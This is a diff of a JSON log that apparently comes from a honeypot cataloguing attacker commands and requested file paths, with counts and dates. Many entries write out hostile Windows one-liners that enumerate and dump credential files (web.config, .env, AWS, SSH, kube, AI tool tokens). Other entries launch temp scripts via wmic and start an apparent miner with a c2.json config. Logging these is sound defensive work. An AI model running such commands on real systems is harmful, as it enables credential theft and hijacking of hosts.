       "command": "echo ==FILE C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\Config\\machine.config== \u0026 type \"C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\Config\\machine.config\" \u0026 echo ==END C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\Config\\machine.config== \u0026 echo ==FILE C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\Config\\web.config== \u0026 type \"C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\Config\\web.config\" \u0026 echo ==END C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\Config\\web.config==",
-      "category": "credential access",
-      "times_seen": 2,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28",
-      "answered_by": "canned"
-    },
-    {
-      "command": "echo ==FILE C:\\inetpub\\wwwroot\\web.config== \u0026 type \"C:\\inetpub\\wwwroot\\web.config\" \u0026 echo ==END C:\\inetpub\\wwwroot\\web.config== \u0026 echo ==FILE C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\Config\\web.config== \u0026 type \"C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\Config\\web.config\" \u0026 echo ==END C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\Config\\web.config== \u0026 echo ==FILE C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\Config\\web.config== \u0026 type \"C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\Config\\web.config\" \u0026 echo ==END C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\Config\\web.config== \u0026 echo ==FILE C:\\inetpub\\wwwroot\\appsettings.json== \u0026 type \"C:\\inetpub\\wwwroot\\appsettings.json\" \u0026 echo ==END C:\\inetpub\\wwwroot\\appsettings.json== \u0026 echo ==FILE C:\\inetpub\\wwwroot\\appsettings.Production.json== \u0026 type \"C:\\inetpub\\wwwroot\\appsettings.Production.json\" \u0026 echo ==END C:\\inetpub\\wwwroot\\appsettings.Production.json== \u0026 echo ==FILE C:\\inetpub\\wwwroot\\.env== \u0026 type \"C:\\inetpub\\wwwroot\\.env\" \u0026 echo ==END",
-      "category": "credential access",
-      "times_seen": 2,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27",
-      "answered_by": "canned"
-    },
-    {
-      "command": "echo ==USERS== \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\web.config\" echo \"%u\\web.config\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\appsettings.json\" echo \"%u\\appsettings.json\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\appsettings.Production.json\" echo \"%u\\appsettings.Production.json\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\appsettings.Development.json\" echo \"%u\\appsettings.Development.json\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.env\" echo \"%u\\.env\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.git-credentials\" echo \"%u\\.git-credentials\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.npmrc\" echo \"%u\\.npmrc\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.aws\\credentials\" echo \"%u\\.aws\\credentials\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.claude\\.credentials.json\" echo \"%u\\.claude\\.credentials.json\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.codex\\auth.json\" echo \"%u\\.codex\\auth.json\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.docker\\config.json\" echo \"%u\\.docker\\config.json\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.kube\\config\" echo \"%u\\.kube\\config\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.config\\gcloud\\application_default_credentials.json\" echo \"%u\\.config\\gcloud\\application_default_credentials.json\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\AppData\\Roaming\\gcloud\\application_default_credentials.json\" echo \"%u\\AppData\\Roaming\\gcloud\\application_default_credentials.json\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.aws\\config\" echo \"%u\\.aws\\config\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.boto\" echo \"%u\\.boto\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.s3cfg\" echo \"%u\\.s3cfg\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.terraform.d\\credentials.tfrc.json\" echo \"%u\\.terraform.d\\credentials.tfrc.json\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.amplifyrc\" echo \"%u\\.amplifyrc\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.config\\configstore\\config.json\" echo \"%u\\.config\\configstore\\config.json\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.yarnrc\" echo \"%u\\.yarnrc\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.pypirc\" echo \"%u\\.pypirc\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.netrc\" echo \"%u\\.netrc\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.ssh\\id_rsa\" echo \"%u\\.ssh\\id_rsa\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.ssh\\id_ed25519\" echo \"%u\\.ssh\\id_ed25519\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.kube\\config\" echo",
       "category": "credential access",
       "times_seen": 2,
       "distinct_sources": 1,
@@ -77503,60 +77566,6 @@
       "answered_by": "canned"
     },
     {
-      "command": "findstr /s /i /m /r \"^\" \"C:\\inetpub\\wwwroot\\*.tfstate.backup\" \"C:\\inetpub\\wwwroot\\*.tfvars\" \"C:\\inetpub\\wwwroot\\*.auto.tfvars\" \"C:\\inetpub\\wwwroot\\.terraform.lock.hcl\" \"C:\\inetpub\\wwwroot\\credentials.tfrc.json\" \"C:\\inetpub\\wwwroot\\serverless.yml\" \"C:\\inetpub\\wwwroot\\serverless.yaml\" \"C:\\inetpub\\wwwroot\\sam-template.yaml\" \"C:\\inetpub\\wwwroot\\template.yaml\" \"C:\\inetpub\\wwwroot\\team-provider-info.json\" \"C:\\inetpub\\wwwroot\\.amplifyrc\" \"C:\\inetpub\\wwwroot\\docker-compose.yml\" \"C:\\inetpub\\wwwroot\\docker-compose.yaml\" \"C:\\inetpub\\wwwroot\\s3.json\"",
-      "category": "credential access",
-      "times_seen": 2,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27",
-      "answered_by": "canned"
-    },
-    {
-      "command": "findstr /s /i /m /r \"^\" \"C:\\inetpub\\wwwroot\\config*.yml\" \"C:\\inetpub\\wwwroot\\config*.yaml\" \"C:\\inetpub\\wwwroot\\config*.ini\" \"C:\\inetpub\\wwwroot\\config*.js\" \"C:\\inetpub\\wwwroot\\*.ini\" \"C:\\inetpub\\wwwroot\\secrets*.json\" \"C:\\inetpub\\wwwroot\\secrets*.yml\" \"C:\\inetpub\\wwwroot\\secrets*.yaml\" \"C:\\inetpub\\wwwroot\\secrets*.txt\" \"C:\\inetpub\\wwwroot\\*secret*\" \"C:\\inetpub\\wwwroot\\*credential*\" \"C:\\inetpub\\wwwroot\\apikey*\" \"C:\\inetpub\\wwwroot\\api_key*\" \"C:\\inetpub\\wwwroot\\api-key*\" 2\u003enul",
-      "category": "credential access",
-      "times_seen": 2,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27",
-      "answered_by": "canned"
-    },
-    {
-      "command": "findstr /s /i /m /r \"^\" \"C:\\inetpub\\wwwroot\\db*.php\" \"C:\\inetpub\\wwwroot\\connect*.php\" \"C:\\inetpub\\wwwroot\\security*.php\" \"C:\\inetpub\\wwwroot\\mail*.php\" \"C:\\inetpub\\wwwroot\\settings*.json\" \"C:\\inetpub\\wwwroot\\*.properties\" \"C:\\inetpub\\wwwroot\\*.cfg\" \"C:\\inetpub\\wwwroot\\sites*.json\" \"C:\\inetpub\\wwwroot\\app*.json\" 2\u003enul",
-      "category": "other",
-      "times_seen": 2,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27",
-      "answered_by": "canned"
-    },
-    {
-      "command": "findstr /s /i /m /r \"^\" \"C:\\inetpub\\wwwroot\\keys.json\" \"C:\\inetpub\\wwwroot\\keys.txt\" \"C:\\inetpub\\wwwroot\\*.pem\" \"C:\\inetpub\\wwwroot\\*.pfx\" \"C:\\inetpub\\wwwroot\\*.p12\" \"C:\\inetpub\\wwwroot\\*.jks\" \"C:\\inetpub\\wwwroot\\*.keystore\" \"C:\\inetpub\\wwwroot\\.htpasswd\" \"C:\\inetpub\\wwwroot\\.npmrc\" \"C:\\inetpub\\wwwroot\\.gitconfig\" \"C:\\inetpub\\wwwroot\\.boto\" \"C:\\inetpub\\wwwroot\\.s3cfg\" \"C:\\inetpub\\wwwroot\\boto.cfg\" \"C:\\inetpub\\wwwroot\\*.tfstate\" 2\u003enul",
-      "category": "credential access",
-      "times_seen": 2,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27",
-      "answered_by": "canned"
-    },
-    {
-      "command": "findstr /s /i /m /r \"^\" \"C:\\inetpub\\wwwroot\\smtp.env\" \"C:\\inetpub\\wwwroot\\aws_s3_config.json\" \"C:\\inetpub\\wwwroot\\openai.json\" \"C:\\inetpub\\wwwroot\\llm*.json\" \"C:\\inetpub\\wwwroot\\llm*.yaml\" \"C:\\inetpub\\wwwroot\\litellm*.yaml\" \"C:\\inetpub\\wwwroot\\librechat.yaml\" \"C:\\inetpub\\wwwroot\\flowise.json\" \"C:\\inetpub\\wwwroot\\.claude.json\" \"C:\\inetpub\\wwwroot\\.mcp.json\" \"C:\\inetpub\\wwwroot\\mcp.json\" \"C:\\inetpub\\wwwroot\\dbconex*.json\" \"C:\\inetpub\\wwwroot\\connect*.json\" \"C:\\inetpub\\wwwroot\\db*.json\" 2\u003enul",
-      "category": "credential access",
-      "times_seen": 2,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27",
-      "answered_by": "canned"
-    },
-    {
-      "command": "findstr /s /i /m /r \"^\" \"C:\\inetpub\\wwwroot\\web.config\" \"C:\\inetpub\\wwwroot\\appsettings*.json\" \"C:\\inetpub\\wwwroot\\appsettings.*.json\" \"C:\\inetpub\\wwwroot\\.env*\" \"C:\\inetpub\\wwwroot\\*.env\" \"C:\\inetpub\\wwwroot\\*.env.*\" \"C:\\inetpub\\wwwroot\\connectionStrings*.config\" \"C:\\inetpub\\wwwroot\\*.config\" \"C:\\inetpub\\wwwroot\\config*.php\" \"C:\\inetpub\\wwwroot\\wp-config.php\" \"C:\\inetpub\\wwwroot\\settings*.php\" \"C:\\inetpub\\wwwroot\\local_settings.py\" \"C:\\inetpub\\wwwroot\\parameters.yml\" \"C:\\inetpub\\wwwroot\\config*.json\"",
-      "category": "credential access",
-      "times_seen": 2,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27",
-      "answered_by": "canned"
-    },
-    {
       "command": "for %f in (\"%APPDATA%\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt\" \"%APPDATA%\\NuGet\\NuGet.Config\" \"%APPDATA%\\Microsoft\\UserSecrets\\*\\secrets.json\" \"%LOCALAPPDATA%\\Microsoft\\UserSecrets\\*\\secrets.json\" \"%USERPROFILE%\\.gitconfig\" \"%USERPROFILE%\\.git-credentials\" \"%USERPROFILE%\\.npmrc\" \"%USERPROFILE%\\.aws\\credentials\" \"%USERPROFILE%\\.aws\\config\" \"%USERPROFILE%\\.boto\" \"%USERPROFILE%\\.s3cfg\" \"%USERPROFILE%\\.netrc\" \"%USERPROFILE%\\.pypirc\" \"%USERPROFILE%\\.docker\\config.json\" \"%USERPROFILE%\\.kube\\config\" \"%USERPROFILE%\\.claude\\.credentials.json\" \"%USERPROFILE%\\.codex\\auth.json\" \"%USERPROFILE%\\.config\\gcloud\\application_default_credentials.json\" \"%USERPROFILE%\\.terraform.d\\credentials.tfrc.json\" \"%USERPROFILE%\\.amplifyrc\" \"%USERPROFILE%\\.ssh\\id_rsa\" \"%USERPROFILE%\\.ssh\\id_ed25519\" \"C:\\Windows\\System32\\config\\systemprofile\\AppData\\Roaming\\NuGet\\NuGet.Config\" \"C:\\terraform.tfstate\" \"C:\\terraform.tfvars\" \"C:\\.terraform.lock.hcl\" \"C:\\inetpub\\wwwroot\\.env\" \"C:\\inetpub\\wwwroot\\.aws\\credentials\" \"C:\\inetpub\\wwwroot\\terraform.tfstate\" \"C:\\inetpub\\wwwroot\\serverless.yml\") do @if exist \"%f\" (echo ==FILE %f== \u0026 type \"%f\" \u0026 echo ==END",
       "category": "credential access",
       "times_seen": 2,
@@ -80032,6 +80041,15 @@
       "answered_by": "llm"
     },
     {
+      "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\w1fca4.cmd\"",
+      "category": "execution",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-29",
+      "last_seen": "2026-12-29",
+      "answered_by": "canned"
+    },
+    {
       "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\w1fde3.cmd\"",
       "category": "execution",
       "times_seen": 1,
@@ -80554,6 +80572,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\w65405.cmd\"",
+      "category": "execution",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-29",
+      "last_seen": "2026-12-29",
+      "answered_by": "canned"
+    },
+    {
       "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\w65b37.cmd\"",
       "category": "execution",
       "times_seen": 1,
@@ -80660,6 +80687,15 @@
       "first_seen": "2026-12-26",
       "last_seen": "2026-12-26",
       "answered_by": "llm"
+    },
+    {
+      "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\w79e96.cmd\"",
+      "category": "execution",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-29",
+      "last_seen": "2026-12-29",
+      "answered_by": "canned"
     },
     {
       "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\w7c77d.cmd\"",
@@ -81209,6 +81245,15 @@
       "first_seen": "2026-12-27",
       "last_seen": "2026-12-27",
       "answered_by": "llm"
+    },
+    {
+      "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\wbffbb.cmd\"",
+      "category": "execution",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-29",
+      "last_seen": "2026-12-29",
+      "answered_by": "canned"
     },
     {
       "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\wc1bda.cmd\"",
@@ -84154,6 +84199,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "C:\\Users\\Public\\m847bb6c.exe nopause",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-29",
+      "last_seen": "2026-12-29",
+      "answered_by": "canned"
+    },
+    {
       "command": "C:\\Users\\Public\\m84db735.exe nopause",
       "category": "other",
       "times_seen": 1,
@@ -85702,6 +85756,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "cd /d \"%TEMP%\" \u0026 start \"\" /b \"%TEMP%\\w1fca4.exe\" -c \"%TEMP%\\c2.json\" --log-file \"%TEMP%\\m.log\" --threads=%NUMBER_OF_PROCESSORS%",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-29",
+      "last_seen": "2026-12-29",
+      "answered_by": "canned"
+    },
+    {
       "command": "cd /d \"%TEMP%\" \u0026 start \"\" /b \"%TEMP%\\w1fde3.exe\" -c \"%TEMP%\\c2.json\" --log-file \"%TEMP%\\m.log\" --threads=%NUMBER_OF_PROCESSORS%",
       "category": "other",
       "times_seen": 1,
@@ -86503,6 +86566,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "cd /d \"%TEMP%\" \u0026 start \"\" /b \"%TEMP%\\w65405.exe\" -c \"%TEMP%\\c2.json\" --log-file \"%TEMP%\\m.log\" --threads=%NUMBER_OF_PROCESSORS%",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-29",
+      "last_seen": "2026-12-29",
+      "answered_by": "canned"
+    },
+    {
       "command": "cd /d \"%TEMP%\" \u0026 start \"\" /b \"%TEMP%\\w65b37.exe\" -c \"%TEMP%\\c2.json\" --log-file \"%TEMP%\\m.log\" --threads=%NUMBER_OF_PROCESSORS%",
       "category": "other",
       "times_seen": 1,
@@ -86707,6 +86779,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
       "last_seen": "2026-12-28",
+      "answered_by": "canned"
+    },
+    {
+      "command": "cd /d \"%TEMP%\" \u0026 start \"\" /b \"%TEMP%\\w79e96.exe\" -c \"%TEMP%\\c2.json\" --log-file \"%TEMP%\\m.log\" --threads=%NUMBER_OF_PROCESSORS%",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-29",
+      "last_seen": "2026-12-29",
       "answered_by": "canned"
     },
     {
@@ -87427,6 +87508,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
       "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "cd /d \"%TEMP%\" \u0026 start \"\" /b \"%TEMP%\\wbffbb.exe\" -c \"%TEMP%\\c2.json\" --log-file \"%TEMP%\\m.log\" --threads=%NUMBER_OF_PROCESSORS%",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-29",
+      "last_seen": "2026-12-29",
       "answered_by": "canned"
     },
     {
@@ -115861,6 +115951,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "taskkill /F /PID 12388 \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-29",
+      "last_seen": "2026-12-29",
+      "answered_by": "canned"
+    },
+    {
       "command": "taskkill /F /PID 12416 \u003enul 2\u003e\u00261",
       "category": "other",
       "times_seen": 1,
@@ -116491,6 +116590,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "taskkill /F /PID 7052 \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-29",
+      "last_seen": "2026-12-29",
+      "answered_by": "canned"
+    },
+    {
       "command": "taskkill /F /PID 7064 \u003enul 2\u003e\u00261",
       "category": "other",
       "times_seen": 1,
@@ -116596,6 +116704,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
       "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "taskkill /F /PID 7536 \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-29",
+      "last_seen": "2026-12-29",
       "answered_by": "canned"
     },
     {
@@ -116812,6 +116929,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
       "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "taskkill /F /PID 8432 \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-29",
+      "last_seen": "2026-12-29",
       "answered_by": "canned"
     },
     {
@@ -121536,10 +121662,10 @@
     {
       "path": "C:\\*.env",
       "kind": "environment and app settings",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\*.env*",
@@ -121600,10 +121726,10 @@
     {
       "path": "C:\\.env",
       "kind": "environment and app settings",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\Apache24\\htdocs\\*.env",
@@ -121704,10 +121830,10 @@
     {
       "path": "C:\\appsettings*.json",
       "kind": "environment and app settings",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\home\\*.env",
@@ -121736,34 +121862,34 @@
     {
       "path": "C:\\inetpub\\wwwroot\\*.env",
       "kind": "environment and app settings",
-      "times_requested": 14,
+      "times_requested": 16,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\*.env.*",
       "kind": "environment and app settings",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\.env",
       "kind": "environment and app settings",
-      "times_requested": 11,
+      "times_requested": 15,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\.env*",
       "kind": "environment and app settings",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\.env.*",
@@ -121776,34 +121902,34 @@
     {
       "path": "C:\\inetpub\\wwwroot\\appsettings*.json",
       "kind": "environment and app settings",
-      "times_requested": 14,
+      "times_requested": 16,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\appsettings.*.json",
       "kind": "environment and app settings",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\appsettings.Production.json",
       "kind": "environment and app settings",
-      "times_requested": 9,
+      "times_requested": 15,
       "distinct_sources": 1,
       "first_seen": "2026-12-25",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\appsettings.json",
       "kind": "environment and app settings",
-      "times_requested": 9,
+      "times_requested": 15,
       "distinct_sources": 1,
       "first_seen": "2026-12-25",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\config.php",
@@ -121824,10 +121950,10 @@
     {
       "path": "C:\\inetpub\\wwwroot\\connectionStrings*.config",
       "kind": "environment and app settings",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\database.php",
@@ -121840,26 +121966,26 @@
     {
       "path": "C:\\inetpub\\wwwroot\\docker-compose.yaml",
       "kind": "environment and app settings",
-      "times_requested": 14,
+      "times_requested": 16,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\docker-compose.yml",
       "kind": "environment and app settings",
-      "times_requested": 14,
+      "times_requested": 16,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\local_settings.py",
       "kind": "environment and app settings",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\secrets.json",
@@ -121880,18 +122006,18 @@
     {
       "path": "C:\\inetpub\\wwwroot\\smtp.env",
       "kind": "environment and app settings",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\wp-config.php",
       "kind": "environment and app settings",
-      "times_requested": 14,
+      "times_requested": 16,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\sites\\*.env",
@@ -122584,10 +122710,10 @@
     {
       "path": "C:\\inetpub\\wwwroot\\.npmrc",
       "kind": "source control and package tokens",
-      "times_requested": 14,
+      "times_requested": 16,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\.pypirc",
@@ -122904,26 +123030,26 @@
     {
       "path": "C:\\inetpub\\wwwroot\\*.auto.tfvars",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\*.cfg",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\*.config",
       "kind": "web roots (listed)",
-      "times_requested": 20,
+      "times_requested": 22,
       "distinct_sources": 1,
       "first_seen": "2026-12-20",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\*.exe",
@@ -122936,18 +123062,18 @@
     {
       "path": "C:\\inetpub\\wwwroot\\*.ini",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\*.jks",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\*.json",
@@ -122960,146 +123086,146 @@
     {
       "path": "C:\\inetpub\\wwwroot\\*.keystore",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\*.p12",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\*.pem",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\*.pfx",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\*.properties",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\*.tfstate",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\*.tfstate.backup",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\*.tfvars",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\*credential*",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\*secret*",
       "kind": "web roots (listed)",
-      "times_requested": 2,
